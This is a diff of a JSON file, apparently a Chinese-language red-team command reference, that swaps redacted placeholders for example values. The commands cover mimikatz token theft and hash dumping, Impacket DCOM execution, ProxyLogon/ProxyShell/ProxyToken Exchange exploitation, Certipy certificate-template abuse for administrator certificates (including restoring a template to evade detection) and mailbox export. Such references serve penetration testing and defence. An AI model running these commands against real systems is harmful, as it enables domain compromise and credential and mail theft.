@@ -115,7 +115,7 @@
       },
       {
         "title": "查询攻击路径",
-        "command": "MATCH p=shortestPath((n:User)-[*1..]->(m:Group)) WHERE m.name=\"DOMAIN <EMAIL-REDACTED>\" RETURN p",
+        "command": "MATCH p=shortestPath((n:User)-[*1..]->(m:Group)) WHERE m.name=\"DOMAIN ADMINS@DOMAIN.COM\" RETURN p",
         "description": "查询到域管理员的最短路径",
         "platform": "all",
         "syntaxBreakdown": []
@@ -2375,7 +2375,7 @@
       },
       {
         "title": "窃取令牌",
-        "command": "mimikatz.exe \"privilege::debug\" \"token:<REDACTED> /domainuser:Administrator\" \"exit\"",
+        "command": "mimikatz.exe \"privilege::debug\" \"token::elevate /domainuser:Administrator\" \"exit\"",
         "description": "窃取指定用户的令牌",
         "platform": "windows",
         "requiresAdmin": true,
@@ -2783,7 +2783,7 @@
     "execution": [
       {
         "title": "BloodHound分析",
-        "command": "MATCH p=shortestPath((n:User)-[*1..]->(m:Group)) WHERE m.name=\"DOMAIN <EMAIL-REDACTED>\" RETURN p",
+        "command": "MATCH p=shortestPath((n:User)-[*1..]->(m:Group)) WHERE m.name=\"DOMAIN ADMINS@DOMAIN.COM\" RETURN p",
         "description": "查询到域管理员的最短路径",
         "platform": "all",
         "syntaxBreakdown": []
@@ -5651,7 +5651,7 @@
       },
       {
         "title": "Impacket DCOM",
-        "command": "python dcomexec.py -object Excel.Application domain/user:<EMAIL-REDACTED>",
+        "command": "python dcomexec.py -object Excel.Application domain/user:password@target.com",
         "description": "使用Impacket执行",
         "platform": "linux",
         "syntaxBreakdown": []
@@ -5704,7 +5704,7 @@
       },
       {
         "title": "Impacket执行",
-        "command": "python dcomexec.py -object MMC20.Application domain/user:<EMAIL-REDACTED>",
+        "command": "python dcomexec.py -object MMC20.Application domain/user:password@target.com",
         "description": "使用Impacket",
         "platform": "linux",
         "syntaxBreakdown": []
@@ -5919,7 +5919,7 @@
     "execution": [
       {
         "title": "获取DSRM密码",
-        "command": "mimikatz # lsadump::lsa /patch /name:krbtgt\n或\nmimikatz # token:<REDACTED> # lsadump::sam",
+        "command": "mimikatz # lsadump::lsa /patch /name:krbtgt\n或\nmimikatz # token::elevate\nmimikatz # lsadump::sam",
         "description": "获取DSRM账户哈希",
         "platform": "windows",
         "syntaxBreakdown": []
@@ -7208,7 +7208,7 @@
       },
       {
         "title": "利用脚本",
-        "command": "python proxylogon.py -u https://exchange.com -e <EMAIL-REDACTED>\n获取管理员邮箱访问权限",
+        "command": "python proxylogon.py -u https://exchange.com -e admin@domain.com\n获取管理员邮箱访问权限",
         "description": "利用ProxyLogon",
         "platform": "linux",
         "syntaxBreakdown": [
@@ -7260,21 +7260,21 @@
     "execution": [
       {
         "title": "探测漏洞",
-        "command": "curl -k \"https://exchange.com/autodiscover/autodiscover.json?@foo.com/mapi/nspi?&Email=autodiscover/<EMAIL-REDACTED>\"\n检查是否存在漏洞",
+        "command": "curl -k \"https://exchange.com/autodiscover/autodiscover.json?@foo.com/mapi/nspi?&Email=autodiscover/autodiscover.json%3f@foo.com\"\n检查是否存在漏洞",
         "description": "探测漏洞",
         "platform": "linux",
         "syntaxBreakdown": []
       },
       {
         "title": "利用脚本",
-        "command": "python proxyshell.py -u https://exchange.com -e <EMAIL-REDACTED>\n获取邮箱访问并执行命令",
+        "command": "python proxyshell.py -u https://exchange.com -e admin@domain.com\n获取邮箱访问并执行命令",
         "description": "利用ProxyShell",
         "platform": "linux",
         "syntaxBreakdown": []
       },
       {
         "title": "获取邮件",
-        "command": "GET /autodiscover/autodiscover.json?@domain.com/owa/?&Email=<EMAIL-REDACTED> HTTP/1.1\n访问邮箱内容",
+        "command": "GET /autodiscover/autodiscover.json?@domain.com/owa/?&Email=admin@domain.com HTTP/1.1\n访问邮箱内容",
         "description": "访问邮箱",
         "platform": "all",
         "syntaxBreakdown": []
@@ -7420,14 +7420,14 @@
     "execution": [
       {
         "title": "探测ESC2模板",
-        "command": "certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP\n查找Any Purpose或CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT模板",
+        "command": "certipy find -u user@domain.com -p password -dc-ip DC_IP\n查找Any Purpose或CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT模板",
         "description": "探测ESC2模板",
         "platform": "linux",
         "syntaxBreakdown": []
       },
       {
         "title": "请求证书",
-        "command": "certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -target DC_IP -template VULNERABLE_TEMPLATE -upn <EMAIL-REDACTED>",
+        "command": "certipy req -u user@domain.com -p password -ca CA_NAME -target DC_IP -template VULNERABLE_TEMPLATE -upn administrator@domain.com",
         "description": "请求管理员证书",
         "platform": "linux",
         "syntaxBreakdown": [
@@ -7481,21 +7481,21 @@
     "execution": [
       {
         "title": "探测ESC3",
-        "command": "certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP\n查找具有Enrollment Agent权限的模板",
+        "command": "certipy find -u user@domain.com -p password -dc-ip DC_IP\n查找具有Enrollment Agent权限的模板",
         "description": "探测ESC3配置",
         "platform": "linux",
         "syntaxBreakdown": []
       },
       {
         "title": "获取注册代理证书",
-        "command": "certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template EnrollmentAgent\n获取注册代理证书",
+        "command": "certipy req -u user@domain.com -p password -ca CA_NAME -template EnrollmentAgent\n获取注册代理证书",
         "description": "获取注册代理证书",
         "platform": "linux",
         "syntaxBreakdown": []
       },
       {
         "title": "代表其他用户请求证书",
-        "command": "certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template User -on-behalf-of DOMAIN\\\\Administrator -pfx agent.pfx",
+        "command": "certipy req -u user@domain.com -p password -ca CA_NAME -template User -on-behalf-of DOMAIN\\\\Administrator -pfx agent.pfx",
         "description": "代表管理员请求证书",
         "platform": "linux",
         "syntaxBreakdown": [
@@ -7542,21 +7542,21 @@
     "execution": [
       {
         "title": "探测ESC4",
-        "command": "certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP\n查找用户有写权限的模板",
+        "command": "certipy find -u user@domain.com -p password -dc-ip DC_IP\n查找用户有写权限的模板",
         "description": "探测模板权限",
         "platform": "linux",
         "syntaxBreakdown": []
       },
       {
         "title": "修改模板配置",
-        "command": "certipy template -u <EMAIL-REDACTED> -p password -template VULNERABLE_TEMPLATE -save-old\n修改模板为ESC1配置",
+        "command": "certipy template -u user@domain.com -p password -template VULNERABLE_TEMPLATE -save-old\n修改模板为ESC1配置",
         "description": "修改模板配置",
         "platform": "linux",
         "syntaxBreakdown": []
       },
       {
         "title": "请求证书",
-        "command": "certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template VULNERABLE_TEMPLATE -upn <EMAIL-REDACTED>",
+        "command": "certipy req -u user@domain.com -p password -ca CA_NAME -template VULNERABLE_TEMPLATE -upn administrator@domain.com",
         "description": "请求管理员证书",
         "platform": "linux",
         "syntaxBreakdown": [
@@ -7574,7 +7574,7 @@
       },
       {
         "title": "恢复模板配置",
-        "command": "certipy template -u <EMAIL-REDACTED> -p password -template VULNERABLE_TEMPLATE -configuration old_config.json\n恢复原配置避免检测",
+        "command": "certipy template -u user@domain.com -p password -template VULNERABLE_TEMPLATE -configuration old_config.json\n恢复原配置避免检测",
         "description": "恢复模板配置",
         "platform": "linux",
         "syntaxBreakdown": []
@@ -7610,14 +7610,14 @@
     "execution": [
       {
         "title": "探测ESC6",
-        "command": "certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP\n查找EDITF_ATTRIBUTESUBJECTALTNAME2标志",
+        "command": "certipy find -u user@domain.com -p password -dc-ip DC_IP\n查找EDITF_ATTRIBUTESUBJECTALTNAME2标志",
         "description": "探测CA配置",
         "platform": "linux",
         "syntaxBreakdown": []
       },
       {
         "title": "请求证书",
-        "command": "certipy req -u <EMAIL-REDACTED> -p password -ca CA_NAME -template User -alt <EMAIL-REDACTED>\n使用-alt参数指定SAN",
+        "command": "certipy req -u user@domain.com -p password -ca CA_NAME -template User -alt administrator@domain.com\n使用-alt参数指定SAN",
         "description": "请求管理员证书",
         "platform": "linux",
         "syntaxBreakdown": [
@@ -7671,7 +7671,7 @@
     "execution": [
       {
         "title": "探测ESC8",
-        "command": "certipy find -u <EMAIL-REDACTED> -p password -dc-ip DC_IP\n查找HTTP证书端点",
+        "command": "certipy find -u user@domain.com -p password -dc-ip DC_IP\n查找HTTP证书端点",
         "description": "探测HTTP端点",
         "platform": "linux",
         "syntaxBreakdown": []
@@ -8342,14 +8342,14 @@
     "execution": [
       {
         "title": "检测漏洞",
-        "command": "使用ProxyToken工具:\npython proxytoken.py -u https://exchange.com -e <EMAIL-REDACTED>\n检测是否存在漏洞",
+        "command": "使用ProxyToken工具:\npython proxytoken.py -u https://exchange.com -e user@domain.com\n检测是否存在漏洞",
         "description": "检测漏洞",
         "platform": "linux",
         "syntaxBreakdown": []
       },
       {
         "title": "利用漏洞",
-        "command": "python proxytoken.py -u https://exchange.com -e <EMAIL-REDACTED> -a\n获取用户邮箱访问权限",
+        "command": "python proxytoken.py -u https://exchange.com -e user@domain.com -a\n获取用户邮箱访问权限",
         "description": "获取邮箱访问",
         "platform": "linux",
         "syntaxBreakdown": [
@@ -8408,7 +8408,7 @@
       },
       {
         "title": "EWS访问",
-        "command": "使用Impacket:\npython exchanger.py domain/user:<EMAIL-REDACTED>\n或使用EWSTools",
+        "command": "使用Impacket:\npython exchanger.py domain/user:password@exchange.com\n或使用EWSTools",
         "description": "EWS API访问",
         "platform": "linux",
         "syntaxBreakdown": []
@@ -8438,7 +8438,7 @@
       },
       {
         "title": "导出邮箱",
-        "command": "PowerShell:\nNew-MailboxExportRequest -Mailbox <EMAIL-REDACTED> -FilePath \"\\\\server\\share\\user.pst\"\n导出邮箱为PST文件",
+        "command": "PowerShell:\nNew-MailboxExportRequest -Mailbox user@domain.com -FilePath \"\\\\server\\share\\user.pst\"\n导出邮箱为PST文件",
         "description": "导出邮箱",
         "platform": "windows",
         "syntaxBreakdown": []
